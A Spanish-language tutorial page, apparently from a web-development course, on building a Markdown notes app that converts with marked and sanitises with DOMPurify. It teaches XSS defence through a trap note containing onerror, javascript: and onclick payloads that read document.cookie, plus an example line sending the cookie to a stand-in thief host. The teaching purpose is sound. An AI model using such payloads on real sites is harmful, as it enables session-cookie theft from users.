@@ -1,0 +1,327 @@
+---
+slug: notas-markdown
+carpeta: librerias/02-notas-markdown
+horas: 5
+intro: 'Notas es una libreta en Markdown. Lo que escribes a la izquierda se ve a la derecha como una página de verdad, <b>en una compu y en un teléfono a la vez</b>. La convierte <b>marked</b> y la limpia <b>DOMPurify</b>. Una de las notas, «Me llegó por WhatsApp», es una trampa: trae escondido un ataque XSS que lee tu cookie. Primero lo ves correr, con solo marked, y después ves cómo DOMPurify lo desarma. También la comparas con el parser que escribiste en el proyecto 18. <b>El HTML, el CSS, tu parser del 18, los colores del editor y las pruebas ya están hechos</b>: tú escribes el código en 10 pasos.'
+lecciones: [herramientas/npm, herramientas/vite, herramientas/typescript, herramientas/testing, navegador/seguridad, navegador/dom, navegador/guardar-datos, biblioteca-estandar/expresiones-regulares]
+---
+import Paso from '../../components/proyectos/Paso.astro';
+import Comprueba from '../../components/proyectos/Comprueba.astro';
+import Pistas from '../../components/proyectos/Pistas.astro';
+import Nota from '../../components/Nota.astro';
+import Oficial from '../../components/Oficial.astro';
+
+## Lo nuevo de este proyecto
+
+### Convertir y limpiar son dos trabajos
+
+En el proyecto 18 escribiste tu propio parser de Markdown, y tenías que hacer dos cosas a la vez: **entender** el Markdown y **cuidar** que nada peligroso llegara a la página. Por eso escapabas todo y quitabas el HTML pegado. Aquí cada trabajo lo hace una librería distinta:
+
+| Librería | Qué hace | Qué **no** hace |
+| --- | --- | --- |
+| **marked** | Convierte Markdown en HTML, rápido y completo: también tablas, casillas `- [x]`, `~~tachado~~` y direcciones sueltas | No revisa nada: el HTML que viene dentro del Markdown pasa tal cual, con su `onerror` y su `javascript:` |
+| **DOMPurify** | Lee cualquier HTML y le saca lo que puede correr código, dejando todo lo demás | No entiende Markdown: solo limpia HTML |
+
+Juntas son lo que usa cualquier app que muestra texto escrito por otros (comentarios, mensajes, notas): **primero marked, después DOMPurify, y recién entonces `innerHTML`**. Así lo dice la documentación de marked, que no limpia el HTML a propósito: se lo deja a otra herramienta, hecha solo para eso.
+
+<Oficial enlaces={[{ nombre: 'marked', url: 'https://marked.js.org' }, { nombre: 'DOMPurify', url: 'https://github.com/cure53/DOMPurify#readme' }]} />
+
+### El ataque de la nota trampa
+
+Un ataque XSS consigue que **código ajeno corra en tu página**, con tus permisos: puede leer tu cookie de sesión, ver lo que escribes o hacer clics por ti ([Seguridad](/navegador/seguridad)). La nota trampa trae cuatro formas, como si alguien la hubiera copiado de un mensaje:
+
+```html
+<img src="x" onerror="robar(document.cookie)">
+<script>robar(document.cookie)</script>
+[Reclama tu descuento](javascript:robar(document.cookie))
+<a href="https://ofertas-cusco.example" onclick="robar(document.cookie)">Ver la oferta</a>
+```
+
+- La imagen no existe (`src="x"`), así que el navegador dispara su **`onerror`** apenas la dibuja, sin que nadie haga clic.
+- El **`<script>`**, en cambio, no corre: el navegador no ejecuta los scripts que entran con `innerHTML`. Por eso los ataques de verdad usan atributos `on…`.
+- El enlace a **`javascript:`** corre su código cuando haces clic.
+- El **`onclick`** se esconde en un enlace que parece normal.
+
+En la app, `robar()` solo muestra la cookie. Un ataque de verdad haría `fetch('https://ladron.example/?c=' + document.cookie)`, y con esa cookie el atacante entraría a tu cuenta.
+
+### Los archivos del proyecto
+
+```
+src/
+  notas.ts        qué es una nota, las de ejemplo, su título; guardarlas    ← todos lo usan
+  convertir.ts    marked, DOMPurify y sus ganchos, y armar() con tres modos   ← proyecto18
+  proyecto18.ts   tu parser del proyecto 18, en TypeScript                    (ya hecho)
+  resaltado.ts    los colores del Markdown y del HTML                         (ya hecho)
+  vista.ts        la página, la lista, el informe, el robo y el código        ← notas, convertir
+  main.ts         junta todo: lee lo que escribes y dibuja                    ← todos
+public/
+  fotos/          las fotos de las notas de ejemplo
+```
+
+Como en el proyecto 1, **las funciones que deciden no tocan la pantalla**: `tituloDe()`, `limpiar()` o `armar()` reciben texto y devuelven datos, y Vitest las prueba en Node. DOMPurify necesita un navegador para leer el HTML. En las pruebas, **jsdom** hace de navegador: la primera línea de `convertir.test.ts`, `// @vitest-environment jsdom`, se lo pide a Vitest ([Pruebas](/herramientas/testing)). Los pasos 1 a 5 se comprueban con las pruebas, y desde el 6 cada paso tiene su bloque y **unas líneas en `main.ts`**.
+
+## Antes de empezar
+
+1. **Necesitas Node 20.19 o más nuevo** (`node --version`).
+2. **Descarga el proyecto inicial** (el botón de arriba), descomprímelo y abre la carpeta en tu editor.
+3. **En una terminal, en esa carpeta, corre `npm install`.** Baja marked y DOMPurify, y Vite, TypeScript, Vitest, jsdom y ESLint, a `node_modules/`.
+4. **Corre `npm run dev`** y abre http://localhost:5173. Están la compu y el teléfono vacíos, y el editor sin nada. Déjalo corriendo.
+
+Las dos librerías están en `package.json` con la versión fija, sin `^`. En un proyecto tuyo, las agregarías con `npm install marked dompurify`. Las dos traen sus tipos de TypeScript, así que no hace falta ningún `@types/` ([npm y dependencias](/herramientas/npm)).
+
+<Nota tipo="consejo">
+**En `inicial/`, `npm run tipos` da errores**: las pruebas importan cosas que todavía no escribiste. Es normal, y se van yendo paso a paso. `npm run dev` funciona igual, porque Vite no revisa los tipos.
+</Nota>
+
+## El paso a paso
+
+### Parte A: convertir y limpiar
+
+<Paso n={1} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`src/notas.ts`**, qué es una nota: un **`id`** y su **`texto`** en Markdown, nada más. Abajo están las tres notas de ejemplo, y la tercera es la trampa.
+
+**`tituloDe(texto)`** no guarda el título aparte: lo busca en el texto. Es la primera línea que empieza con `# `, y si no hay ninguna, la primera línea con algo escrito. Así, al cambiar el título en el editor, cambia en la lista sin hacer nada más.
+
+**`direccionDe(titulo)`** lo convierte en el pedazo de dirección de la barra del navegador: `normalize('NFD')` separa cada letra de su tilde, `\p{Diacritic}` borra las tildes, y todo lo que no es letra ni número se vuelve un guion ([Expresiones regulares](/biblioteca-estandar/expresiones-regulares)).
+
+<Comprueba>
+
+`npx vitest run src/notas.test.ts -t "paso 1"` pasa: «Arequipa en dos días» da `arequipa-en-dos-dias`, y una nota vacía se llama «Sin título».
+
+</Comprueba>
+
+<Pistas>
+
+- `find(…)?.replace(…) ?? find(…)`: si no hay ningún `# `, el `?.` corta la cadena y da `undefined`, y el `??` prueba con la primera línea.
+- Un `## Subtítulo` no cuenta como título: la expresión pide `#` y un espacio justo después.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={2} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`src/convertir.ts`**, **`conMarked(md)`**: una sola línea con **`marked.parse()`**, que recibe el Markdown y devuelve el HTML como texto.
+
+- **`gfm: true`** es el Markdown de GitHub (ya viene prendido, pero así se lee): suma tablas, casillas, tachado y direcciones que se vuelven enlace solas.
+- **`async: false`**: marked puede trabajar con extensiones asíncronas, y entonces devuelve una promesa. Con `async: false`, TypeScript sabe que devuelve un `string`.
+
+<Comprueba>
+
+`npx vitest run src/convertir.test.ts -t "paso 2"` pasa. Mira la última prueba: **el HTML de la nota trampa sale entero**, con `onerror="robar(document.cookie)"` y el `href="javascript:…"`. marked no revisa, y no es un error: solo convierte.
+
+</Comprueba>
+
+<Pistas>
+
+- Para ver qué hace marked con cualquier texto, en la consola de Node: `node -e "import('marked').then(m => console.log(m.marked.parse('- [x] **hola**')))"`.
+- marked deja pasar el HTML porque el Markdown lo permite: escribir `<kbd>Ctrl</kbd>` dentro de una nota es Markdown válido.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={3} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En el mismo archivo, **`limpiar(html)`** con **`DOMPurify.sanitize()`**. DOMPurify no busca palabras peligrosas con expresiones regulares, que se pueden engañar escribiendo `JaVaScRiPt:` o con un espacio antes. Lee el HTML **con el mismo lector del navegador**, recorre cada etiqueta y cada atributo, y deja solo los de una lista de permitidos. Quita `<script>`, `<iframe>`, cualquier `on…` y los `href` que no son una dirección segura. Los títulos, las tablas, las fotos y los enlaces normales quedan igual.
+
+Después de cada limpieza, **`DOMPurify.removed`** dice qué sacó. Cada elemento es una etiqueta entera (`{ element }`) o un atributo (`{ attribute, from }`, con el elemento al que se lo quitó). **`quitadoDe()`** pasa cada uno a un `Quitado`: su tipo, su nombre, en qué etiqueta estaba y el código que traía. **`describir()`** lo dice en palabras: «el onerror de un \<img\>».
+
+<Comprueba>
+
+`npx vitest run src/convertir.test.ts -t "paso 3"` pasa. La trampa pierde sus cuatro ataques, y `quitado` dice cuáles eran, con su código. La foto, la negrita y el texto de los enlaces siguen ahí. Y las notas sin peligro no pierden nada, ni las casillas.
+
+</Comprueba>
+
+<Pistas>
+
+- `'element' in r` es un **estrechamiento** de TypeScript: después del `if`, sabe que `r` es un `RemovedElement` y te deja leer `r.element` ([TypeScript](/herramientas/typescript)).
+- `RemovedElement` y `RemovedAttribute` se importan con `type`: son tipos, y al armar desaparecen.
+- DOMPurify **no cambia** las cosas de lugar ni las «arregla»: si quitar algo deja un enlace sin `href`, el enlace queda, como texto.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={4} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+Un **gancho** (hook) es una función que DOMPurify llama en un momento de la limpieza. **`afterSanitizeAttributes`** corre al terminar con los atributos de cada elemento, y aquí hace dos cosas:
+
+- **Marca dónde quitó algo.** En ese momento, `DOMPurify.removed` ya tiene los atributos que le sacó a este elemento (los que tienen `from` igual a él). Sus nombres van a **`data-quitado`**, y en el paso 7 la página dibuja ahí una etiqueta verde.
+- **Abre los enlaces de afuera en otra pestaña**, con `target="_blank"` y `rel="noopener noreferrer"`. Sin `noopener`, la página que abres podría cambiar la tuya con `window.opener`.
+
+Se registra una sola vez, al cargar el archivo, y sirve para todas las limpiezas.
+
+<Comprueba>
+
+`npx vitest run src/convertir.test.ts -t "paso 4"` pasa: en la trampa hay tres elementos con `data-quitado` (la imagen, el enlace sin `href` y el del `onclick`), y el enlace a Wikipedia se abre aparte.
+
+</Comprueba>
+
+<Pistas>
+
+- Lo que agrega un gancho **después** de limpiar ya no se revisa. Por eso solo pone valores fijos (`_blank`) o nombres de atributos que DOMPurify acaba de sacar, y nunca algo copiado de la nota.
+- `<script>` no tiene marca porque se fue entero: no queda ningún elemento donde ponerla.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={5} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+**`armar(md, modo)`** es lo único que va a usar la pantalla. Arma la página de tres formas:
+
+- **`seguro`**: marked y después DOMPurify. Lo que hace cualquier app de verdad.
+- **`marked`**: solo marked, sin limpiar. Sirve para ver el ataque.
+- **`propio`**: tu parser del proyecto 18, que está en `proyecto18.ts`. Es el mismo de aquel proyecto, sin el árbol ni los números de línea, y devuelve sus avisos.
+
+**`noEntiende(md)`** busca en el texto lo que marked convierte y tu parser no: tablas, casillas, tachado y direcciones sueltas. Antes de buscar, borra las direcciones de los enlaces, para no confundir `[Arequipa](https://…)` con una dirección suelta.
+
+<Comprueba>
+
+`npm test` pasa entero. Tu parser también desarma la trampa, con cuatro avisos, pero en «Arequipa en dos días» no hay `<table>`: no sabe leer tablas.
+
+</Comprueba>
+
+<Pistas>
+
+- `{ quitado: [], ...parser18(md) }`: el objeto de tu parser trae `html` y `avisos`, y le falta `quitado`. Con el `...`, se arma el `Pagina` completo en una línea.
+- ¿Por qué no seguir con tu parser? Habría que agregarle tablas, casillas, tachado, notas al pie… Y cada cosa nueva es una oportunidad de dejar pasar algo. marked y DOMPurify tienen miles de usuarios que ya encontraron esos errores.
+
+</Pistas>
+
+</Paso>
+
+### Parte B: la página en los dos aparatos
+
+<Paso n={6} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`src/vista.ts`**, **`pintarPagina(pagina, p)`**: el HTML entra con **`innerHTML`**, la única forma de que el navegador lo lea como etiquetas. Por eso tiene que llegar limpio. **`pintarLista`** arma un botón por nota, con su título y cuántas líneas tiene, **todo con `textContent`**, que nunca se lee como HTML ([El DOM](/navegador/dom)).
+
+La misma página se dibuja dos veces, en la compu y en el teléfono, y no hay dos diseños. Cada pantalla es un contenedor (`container-type: inline-size`), y el CSS de la página usa **`@container`** y unidades **`cqi`**, que miran el ancho de esa pantalla y no el de la ventana. Por eso el título es más chico en el teléfono, y la foto, más alta.
+
+En **`main.ts`** empieza el arranque: las notas, la abierta y el modo; **`pintar()`**, que arma la página y la dibuja en los dos aparatos, con la dirección y la lista; **`abrir(id)`**; y el evento **`input`** del editor, que vuelve a dibujar todo con cada tecla. El `<pre>` de colores de detrás se desplaza junto con el texto.
+
+<Comprueba>
+
+Al abrir se ve «Arequipa en dos días» en la compu y en el teléfono, con la foto y la tabla, y la barra dice `notas.local/arequipa-en-dos-dias`. Escribe en el editor: las dos páginas cambian a la vez. Abre «Me llegó por WhatsApp»: donde iba la imagen del ataque hay un cuadro vacío, y nada más.
+
+</Comprueba>
+
+<Pistas>
+
+- ¿Volver a dibujar todo con cada tecla es lento? Para una nota, no: marked y DOMPurify tardan muy poco. Con notas enormes, se espera a que la persona deje de escribir (un *debounce*), como en el proyecto 18.
+- En el teléfono, las tablas anchas se desplazan de costado: el CSS les pone `display: block` y `overflow-x: auto`.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={7} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`vista.ts`**, **`marcarQuitados(pagina)`** busca los elementos con `data-quitado` y les pone al lado una etiqueta verde con lo que perdieron. **`pintarInforme`** dibuja la caja de abajo a la izquierda, que cambia con el modo:
+
+- **marked + DOMPurify**, en verde: qué quitó, con el código que traía cada cosa.
+- **Solo marked**, en rojo: lo mismo, pero eso llegó a la página sin revisar.
+- **Tu parser del 18**, en azul: sus avisos, y lo que la nota trae y él no entiende, con `Intl.ListFormat` para decir «tablas y direcciones sueltas».
+
+El código de la nota se muestra con `textContent`: en el informe, `robar(document.cookie)` es solo texto.
+
+En **`main.ts`**: los tres botones de arriba (`elegirModo`), y en `pintar`, las marcas, el informe y el botón apretado. En los modos sin DOMPurify, el informe igual dice qué **habría quitado**: `armar(nota.texto, 'seguro').quitado`.
+
+<Comprueba>
+
+En la trampa, el informe dice «DOMPurify revisó la nota y quitó 4 cosas», con su código, y la página tiene tres etiquetas verdes. Toca **Tu parser del 18** y abre «Arequipa en dos días»: la tabla se ve como `| Qué | Cuánto |`. Toca **Solo marked** en la trampa y abre la consola (F12): dice `robar is not defined`. **El código de la nota corrió.** Todavía no hay ninguna función `robar` que lo reciba, y eso es lo que agregas en el paso siguiente.
+
+</Comprueba>
+
+<Pistas>
+
+- Los botones de los modos tienen `aria-pressed`, como los filtros del proyecto 1. Para buscarlos, `#modos [data-modo]`: el `.app` y el informe también tienen un `data-modo`, que usa el CSS para los colores.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={8} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`vista.ts`**, **`pintarRobo`**: el aviso rojo que dice qué cookie se leyó y cuántas veces corrió el ataque.
+
+En **`main.ts`**: una cookie de ejemplo (`document.cookie = 'sesion=…'`) y **`window.robar`**, la función a la que llama la trampa. Para que TypeScript acepte `window.robar`, `declare global` le agrega esa propiedad al tipo `Window`. El botón verde del aviso vuelve a «marked + DOMPurify», y cambiar de modo lo esconde.
+
+<Comprueba>
+
+En la trampa, toca **Solo marked**: aparece «Corrió código que venía escondido en la nota», con `sesion=ana-7f3a9c2e`. Escribe una letra en el editor: el contador sube, porque cada vez que la página se dibuja, la imagen rota se crea otra vez y su `onerror` vuelve a correr. Haz clic en «Reclama tu descuento»: el `javascript:` corre también. Toca **Volver a marked + DOMPurify**: ya no corre nada.
+
+</Comprueba>
+
+<Pistas>
+
+- Una cookie con **`HttpOnly`** no se puede leer desde JavaScript, y un XSS no se la puede llevar. La pone el servidor. Una app de verdad guarda así la sesión, y además usa DOMPurify: son dos capas.
+- Con una **Content Security Policy** que no permita scripts en línea, el navegador tampoco correría el `onerror` ([Seguridad](/navegador/seguridad)). Es otra capa más, no un reemplazo.
+
+</Pistas>
+
+</Paso>
+
+### Parte C: tu libreta
+
+<Paso n={9} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`notas.ts`**, **`guardar`** y **`cargar`**. `localStorage` guarda texto, así que la libreta viaja como JSON ([Guardar datos](/navegador/guardar-datos)). **`cargar()` desconfía** de lo que encuentra. La primera vez no hay nada, y lo guardado puede estar roto: de otra versión de la app, o editado a mano en las DevTools. En esos casos vuelve a una **copia** de las notas de ejemplo. Recibe el almacén como parámetro: en el navegador es `localStorage`, y en las pruebas, uno falso hecho con un `Map`. **`notaNueva()`** usa `crypto.randomUUID()` para el id.
+
+En **`main.ts`**: al arrancar se carga la libreta, y se guarda al abrir una nota y con cada tecla. «Nueva nota» agrega una y deja seleccionado «Nota nueva» para que escribas encima. «Borrar nota» la quita y muestra un aviso con **Deshacer**, que vuelve a poner la lista de antes.
+
+<Comprueba>
+
+`npx vitest run src/notas.test.ts` pasa entero. Cambia el título de una nota y recarga: sigue cambiado, y abierta. Crea una, bórrala y toca «Deshacer»: vuelve. En las DevTools, en *Application → Local Storage*, está `notas-markdown`.
+
+</Comprueba>
+
+<Pistas>
+
+- `EJEMPLOS.map((n) => ({ ...n }))`: sin la copia, escribir en una nota de ejemplo cambiaría `EJEMPLOS`, y «volver a los ejemplos» ya no volvería a nada.
+- `esNota` es una **guarda de tipo** (`n is Nota`): después de `every(esNota)`, TypeScript sabe que el array es de notas.
+
+</Pistas>
+
+</Paso>
+
+<Paso n={10} proyecto="librerias/02-notas-markdown" slug="notas-markdown" prefijo="libreria">
+
+En **`vista.ts`**, **`pintarCodigo(pre, html)`**: el HTML que le llegó a la compu, con colores, como el «Ver código fuente» del navegador. Los colores los pone `colorearHtml()`, de `resaltado.ts`, que escapa todo antes: es seguro usar `innerHTML` con lo que devuelve. marked junta varias etiquetas en una línea, así que antes cada cierre de bloque (`</p>`, `</li>`…) se pone en su propia línea.
+
+En **`main.ts`**: el botón «Ver el código» de la barra de la compu cambia la página por el código, y al revés. Mientras se ve el código, `pintar` lo vuelve a dibujar con cada tecla y con cada modo.
+
+<Comprueba>
+
+En la trampa, toca «Ver el código»: está el `<h1>`, la foto, y en verde los tres `data-quitado="…"`. Toca **Solo marked**: ahora `onerror="robar(document.cookie)"` está en rojo. **Es el mismo texto que antes corrió.** `npm run revisar` pasa entero.
+
+</Comprueba>
+
+<Pistas>
+
+- El código se ve en la compu, pero el teléfono sigue mostrando la página: puedes mirar los dos a la vez mientras escribes.
+
+</Pistas>
+
+</Paso>
+
+## Lo que aprendiste
+
+- A separar **convertir** (marked) de **limpiar** (DOMPurify), y por qué marked no limpia: no es su trabajo.
+- Cómo funciona un ataque **XSS** escondido en un texto: por qué corre el `onerror` y no el `<script>`, y qué se puede llevar.
+- A usar **DOMPurify**: `sanitize`, la lista `removed` de lo que quitó y los **ganchos** para marcar y para abrir los enlaces aparte.
+- Cuándo conviene **una librería en lugar de tu propio código**: tu parser del 18 era seguro, pero marked entiende mucho más, y cada cosa que agregaras era otra puerta.
+- A probar con **jsdom** el código que necesita un navegador.
+- A dibujar la misma página en dos tamaños con **consultas de contenedor**.
+
+## Llévalo más lejos
+
+Ideas para seguir sin guía:
+
+- **Más permisos, con cuidado:** deja pasar `<kbd>` y `<mark>` con `ADD_TAGS`, y prueba que la trampa sigue desarmada.
+- **Código con colores:** con `marked.use()` y una extensión como `marked-highlight`, colorea los bloques de código de las notas, y fíjate que DOMPurify deje pasar los `<span class>`.
+- **Una CSP:** agrega `<meta http-equiv="Content-Security-Policy" content="script-src 'self'">` al `index.html` y prueba **Solo marked** otra vez. ¿Corre el `onerror`?
+- **Pegar una foto:** al pegar una imagen en el editor, guárdala en IndexedDB y escribe `![](nota:foto-1)`. Después, con un gancho de DOMPurify, cambia esa dirección por la del `Blob`.
